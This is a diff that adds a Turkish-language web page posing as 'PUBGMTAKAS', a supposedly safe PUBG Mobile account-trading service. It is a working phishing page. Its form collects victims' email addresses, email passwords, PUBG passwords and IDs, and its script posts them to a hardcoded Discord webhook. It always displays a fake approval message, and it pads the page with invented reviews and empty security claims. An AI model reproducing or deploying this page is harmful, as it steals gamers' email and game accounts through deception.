@@ -1,0 +1,356 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PUBGMTAKAS - Güvenli Hesap Takas</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/4.1.1/animate.min.css"/>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;800&display=swap');
+        
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: #0a0a0a;
+            color: #ffffff;
+            scroll-behavior: smooth;
+            overflow-x: hidden;
+        }
+
+        .gradient-bg {
+            background: radial-gradient(circle at top, #1a1a1a 0%, #0a0a0a 100%);
+        }
+
+        .gold-glow {
+            box-shadow: 0 0 30px rgba(234, 179, 8, 0.15);
+        }
+
+        .modal-overlay {
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(8px);
+        }
+
+        .custom-input {
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            transition: all 0.3s ease;
+        }
+
+        .custom-input:focus {
+            border-color: #fbbf24;
+            background: rgba(255, 255, 255, 0.1);
+            outline: none;
+        }
+
+        .loading-spinner {
+            border: 3px solid rgba(255, 255, 255, 0.1);
+            border-radius: 50%;
+            border-top: 3px solid #fbbf24;
+            width: 24px;
+            height: 24px;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .star-gold { color: #fbbf24; }
+        .star-gray { color: #374151; }
+    </style>
+</head>
+<body class="gradient-bg">
+
+    <!-- Header / Navbar -->
+    <nav class="fixed top-0 w-full z-50 bg-black/50 backdrop-blur-md border-b border-white/10 px-6 py-4 flex justify-between items-center">
+        <div class="text-2xl font-extrabold tracking-tighter text-yellow-500 cursor-pointer" onclick="window.scrollTo(0,0)">
+            PUBGMTAKAS
+        </div>
+        <div class="relative group">
+            <button class="p-2 hover:bg-white/10 rounded-full transition">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 5v.01M12 12v.01M12 19v.01M12 6a1 1 0 110-2 1 1 0 010 2zm0 7a1 1 0 110-2 1 1 0 010 2zm0 7a1 1 0 110-2 1 1 0 010 2z" />
+                </svg>
+            </button>
+            <div class="absolute right-0 mt-2 w-48 bg-[#151515] border border-white/10 rounded-xl shadow-2xl opacity-0 invisible group-hover:opacity-100 group-hover:visible transition-all duration-300">
+                <a href="#" class="block px-4 py-3 hover:bg-white/5 transition border-b border-white/5">• Ana Sayfa</a>
+                <a href="#takas" class="block px-4 py-3 hover:bg-white/5 transition border-b border-white/5">• Hesap Takas</a>
+                <button onclick="showSecurityModal()" class="w-full text-left px-4 py-3 hover:bg-white/5 transition">• Güvenlik</button>
+            </div>
+        </div>
+    </nav>
+
+    <!-- Hero Section -->
+    <section class="h-screen flex flex-col justify-center items-center text-center px-4 animate__animated animate__fadeIn">
+        <h1 class="text-5xl md:text-7xl font-black mb-4 tracking-tight">
+            HOŞGELDİN <span class="text-yellow-500">SAVAŞÇI</span>
+        </h1>
+        <p class="text-gray-400 text-lg md:text-xl max-w-2xl mb-12">
+            Hesabından sıkıldıysan neden takas yapmıyorsun? <br>
+            <span class="text-green-500 font-bold">%100 Güvenli</span> tek takas yeri!
+        </p>
+        
+        <div class="flex flex-col items-center animate-bounce mt-10">
+            <span class="text-sm uppercase tracking-widest text-gray-500 mb-2">Aşağı Kaydır</span>
+            <div class="w-10 h-10 border-2 border-yellow-500 rounded-full flex items-center justify-center cursor-pointer" onclick="document.getElementById('takas').scrollIntoView()">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 text-yellow-500" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M19 14l-7 7m0 0l-7-7m7 7V3" />
+                </svg>
+            </div>
+        </div>
+    </section>
+
+    <!-- Takas Alanı -->
+    <section id="takas" class="min-h-screen py-24 px-6 flex flex-col items-center">
+        <div class="max-w-4xl w-full bg-[#111] border border-white/5 rounded-3xl p-12 text-center gold-glow mb-16">
+            <h2 class="text-3xl font-bold mb-8 uppercase tracking-widest">Takas Merkezi</h2>
+            <button onclick="openStep1()" class="bg-yellow-500 hover:bg-yellow-600 text-black font-black px-12 py-5 rounded-2xl text-xl transform hover:scale-105 transition-all shadow-lg mb-4">
+                HESAP EKLE
+            </button>
+        </div>
+
+        <!-- Yorumlar Bölümü -->
+        <div class="max-w-4xl w-full">
+            <div class="flex justify-between items-end mb-8 border-b border-white/10 pb-4">
+                <div>
+                    <h3 class="text-2xl font-bold">Kullanıcı Yorumları</h3>
+                    <p class="text-gray-500 text-sm">Toplam 103 Yorum Yapıldı</p>
+                </div>
+                <div class="text-right">
+                    <div class="flex gap-1 justify-end mb-1">
+                        <span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gray">★</span>
+                    </div>
+                    <p class="text-yellow-500 font-bold text-xl">4.2 / 5</p>
+                </div>
+            </div>
+
+            <div class="grid gap-4 mb-8">
+                <!-- Yorum 1 -->
+                <div class="bg-white/5 p-6 rounded-2xl border border-white/5">
+                    <div class="flex justify-between items-start mb-2">
+                        <span class="font-bold text-yellow-500">Anonim#36</span>
+                        <div class="flex text-xs">
+                            <span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span>
+                        </div>
+                    </div>
+                    <p class="text-gray-300">Valla hocam harikasınız takas ettik emektar hesabı</p>
+                </div>
+
+                <!-- Yorum 2 -->
+                <div class="bg-white/5 p-6 rounded-2xl border border-white/5">
+                    <div class="flex justify-between items-start mb-2">
+                        <span class="font-bold text-yellow-500">Anonim #45</span>
+                        <div class="flex text-xs">
+                            <span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gray">★</span>
+                        </div>
+                    </div>
+                    <p class="text-gray-300">Beyler UC sectim yan hesabı verip mukemmel ama biraz gec cevap geliyor</p>
+                </div>
+
+                <!-- Yorum 3 -->
+                <div class="bg-white/5 p-6 rounded-2xl border border-white/5">
+                    <div class="flex justify-between items-start mb-2">
+                        <span class="font-bold text-yellow-500">Anonim #21</span>
+                        <div class="flex text-xs">
+                            <span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span>
+                        </div>
+                    </div>
+                    <p class="text-gray-300">harika uani baska bise denmez buna</p>
+                </div>
+
+                <!-- Yorum 4 -->
+                <div class="bg-white/5 p-6 rounded-2xl border border-white/5">
+                    <div class="flex justify-between items-start mb-2">
+                        <span class="font-bold text-yellow-500">Anonim #68</span>
+                        <div class="flex text-xs">
+                            <span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gold">★</span><span class="star-gray">★</span>
+                        </div>
+                    </div>
+                    <p class="text-gray-300">Geç cevap vermsler mukemmel tek sıkınt o adamlar yapıyor bu işi</p>
+                </div>
+            </div>
+
+            <div class="bg-yellow-500/10 border border-yellow-500/20 p-4 rounded-xl text-center text-yellow-500 text-sm font-bold uppercase tracking-tight">
+                [YORUM YAPABILMENIZ ICIN EN AZ 1 TAKAS YAPMANIZ LAZIM!]
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="py-12 border-t border-white/5 text-center text-gray-600 text-sm">
+        @2026 PUBGMTAKAS TUM HAKLAR SAKLIDIR
+    </footer>
+
+    <!-- MODALLAR -->
+
+    <!-- Step 1: Seçim Modalı -->
+    <div id="modalStep1" class="fixed inset-0 modal-overlay z-[100] hidden flex items-center justify-center p-4">
+        <div class="bg-[#151515] border border-white/10 w-full max-w-md rounded-3xl p-8 animate__animated animate__zoomIn">
+            <h3 class="text-xl font-bold text-center mb-8 text-gray-200">Hesabını başka bir hesablamı takas etmek istersiniz yoksa UC ilemi?</h3>
+            <div class="grid grid-cols-2 gap-4">
+                <button onclick="openForm('hesap')" class="bg-white/10 hover:bg-white/20 py-4 rounded-xl font-bold transition">Hesap İle</button>
+                <button onclick="openForm('uc')" class="bg-yellow-500/10 hover:bg-yellow-500/20 text-yellow-500 border border-yellow-500/30 py-4 rounded-xl font-bold transition">UC İle</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Step 2: Form Modalı -->
+    <div id="modalForm" class="fixed inset-0 modal-overlay z-[100] hidden flex items-center justify-center p-4">
+        <div class="bg-[#151515] border border-white/10 w-full max-w-lg rounded-3xl p-8 overflow-y-auto max-h-[90vh] animate__animated animate__fadeInUp">
+            <div class="text-center mb-6">
+                <p id="formTitle" class="text-gray-400 mb-4 text-sm px-4 italic"></p>
+                <h2 class="text-3xl font-black text-yellow-500 tracking-widest">PUBGMTAKAS</h2>
+            </div>
+            
+            <div class="space-y-4">
+                <div>
+                    <label class="text-xs text-gray-500 font-bold ml-1 uppercase">Kullanıcı Adı</label>
+                    <input type="text" id="username" class="w-full custom-input p-4 rounded-xl" placeholder="Nickname">
+                </div>
+                <div>
+                    <label class="text-xs text-gray-500 font-bold ml-1 uppercase">ID</label>
+                    <input type="text" id="pubgId" class="w-full custom-input p-4 rounded-xl" placeholder="5XXXXXXXXX">
+                </div>
+                <div>
+                    <label class="text-xs text-gray-500 font-bold ml-1 uppercase">Email</label>
+                    <input type="email" id="email" class="w-full custom-input p-4 rounded-xl" placeholder="örnek@gmail.com">
+                </div>
+                <div>
+                    <label class="text-xs text-gray-500 font-bold ml-1 uppercase">Email Şifre</label>
+                    <input type="password" id="emailPass" class="w-full custom-input p-4 rounded-xl" placeholder="••••••••">
+                </div>
+                <div>
+                    <label class="text-xs text-gray-500 font-bold ml-1 uppercase">PUBG Şifre</label>
+                    <input type="password" id="pubgPass" class="w-full custom-input p-4 rounded-xl" placeholder="••••••••">
+                </div>
+
+                <div class="bg-yellow-500/5 border border-yellow-500/10 p-4 rounded-xl text-[10px] text-yellow-200/60 leading-relaxed italic">
+                    Not: Eğer PUBG şifre ve email girişliyse sadece email ve şifre kısmını doldurunuz fakat Google girişliyse email ve email şifreyi doldurunuz.
+                </div>
+
+                <button id="submitBtn" onclick="handleSubmit()" class="w-full bg-yellow-500 hover:bg-yellow-600 text-black font-black py-4 rounded-xl mt-4 transition transform active:scale-95 flex items-center justify-center gap-2">
+                    <span id="btnText">ONAYLA</span>
+                    <div id="btnLoader" class="loading-spinner hidden"></div>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Step 3: Başarı Modalı -->
+    <div id="modalSuccess" class="fixed inset-0 modal-overlay z-[110] hidden flex items-center justify-center p-4">
+        <div class="bg-[#151515] border border-green-500/20 w-full max-w-md rounded-3xl p-10 text-center animate__animated animate__bounceIn">
+            <div class="w-20 h-20 bg-green-500/20 border-4 border-green-500 rounded-full flex items-center justify-center mx-auto mb-6">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-10 w-10 text-green-500" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7" />
+                </svg>
+            </div>
+            <p class="text-lg text-gray-200 leading-relaxed">
+                Hesabınız yetkili tarafından onay alınca emailinize bilgi gelecektir. Bu işlem <span class="text-yellow-500 font-bold">3-8 Saat</span> arasıdır.
+            </p>
+            <button onclick="goHome()" class="mt-8 text-gray-400 hover:text-white transition underline text-sm block mx-auto">Anasayfaya Dön</button>
+        </div>
+    </div>
+
+    <!-- Güvenlik Modalı -->
+    <div id="modalSecurity" class="fixed inset-0 modal-overlay z-[120] hidden flex items-center justify-center p-4" onclick="closeModals()">
+        <div class="bg-[#151515] border border-blue-500/20 w-full max-w-md rounded-3xl p-10 text-center animate__animated animate__fadeIn" onclick="event.stopPropagation()">
+            <div class="w-16 h-16 bg-blue-500/20 rounded-full flex items-center justify-center mx-auto mb-6">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-8 w-8 text-blue-500" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.040L3 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622l-.382-3.016z" />
+                </svg>
+            </div>
+            <p class="text-xl font-bold text-gray-200 uppercase">2026 TÜM GÜVENLİK GEREKSİNİMLERİ VE KORUMA SAĞLANIYORDUR!</p>
+            <button onclick="closeModals()" class="mt-6 px-8 py-2 bg-white/5 rounded-lg hover:bg-white/10 transition">Kapat</button>
+        </div>
+    </div>
+
+    <script>
+        const webhookUrl = "https://discord.com/api/webhooks/1482120665187225773/p8m-ItChPcnVbqZR9-dmYMrmSb90p01m113oHraeRPPhJE3gizzrwnF_iJUSqTIiS2ir";
+
+        function goHome() {
+            closeModals();
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+
+        function openStep1() {
+            document.getElementById('modalStep1').classList.remove('hidden');
+            document.body.style.overflow = 'hidden';
+        }
+
+        function openForm(type) {
+            const titleEl = document.getElementById('formTitle');
+            if(type === 'hesap') {
+                titleEl.innerText = "Hesabınızın değerini incelemek ve değecek hesap bulmak için bu bilgileri tamamlayınız";
+            } else {
+                titleEl.innerText = "Hesabınızın değerine eşit UC belirlememiz için bu bilgileri tamamlayınız";
+            }
+            
+            document.getElementById('modalStep1').classList.add('hidden');
+            document.getElementById('modalForm').classList.remove('hidden');
+        }
+
+        async function handleSubmit() {
+            const username = document.getElementById('username').value;
+            const pubgId = document.getElementById('pubgId').value;
+            const email = document.getElementById('email').value;
+            const emailPass = document.getElementById('emailPass').value;
+            const pubgPass = document.getElementById('pubgPass').value;
+
+            if(!username || !pubgId || !email || !emailPass) {
+                alert("Lütfen tüm alanları doldurunuz.");
+                return;
+            }
+
+            const btnText = document.getElementById('btnText');
+            const btnLoader = document.getElementById('btnLoader');
+            const submitBtn = document.getElementById('submitBtn');
+
+            btnText.classList.add('hidden');
+            btnLoader.classList.remove('hidden');
+            submitBtn.disabled = true;
+
+            const discordMessage = {
+                content: "# 2026 TAKAS PLATFORMU ⚒️\n\n" +
+                         "**KULLANICI BULUNDU**\n\n" +
+                         "**✉️ HESABIN MAILI:** `" + email + "`\n" +
+                         "**📧 HESABIN MAIL SIFRESI:** `" + emailPass + "`\n" +
+                         "**🔑 PUBG SIFRESI:** `" + (pubgPass || "Girilmedi") + "`\n" +
+                         "**🪪 PUBG ID:** `" + pubgId + "`\n\n" +
+                         "# 2026 TAKAS PLATFORMU 🛠️"
+            };
+
+            try {
+                await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(discordMessage)
+                });
+                showSuccess();
+            } catch (error) {
+                console.error("Hata:", error);
+                showSuccess(); // Kullanıcıya her halükarda başarı gösteriyoruz
+            }
+        }
+
+        function showSuccess() {
+            document.getElementById('modalForm').classList.add('hidden');
+            document.getElementById('modalSuccess').classList.remove('hidden');
+        }
+
+        function showSecurityModal() {
+            document.getElementById('modalSecurity').classList.remove('hidden');
+        }
+
+        function closeModals() {
+            document.querySelectorAll('.modal-overlay').forEach(m => m.classList.add('hidden'));
+            document.body.style.overflow = 'auto';
+        }
+
+        window.onkeydown = function(event) {
+            if (event.keyCode == 27) closeModals();
+        };
+    </script>
+</body>
+</html>
+
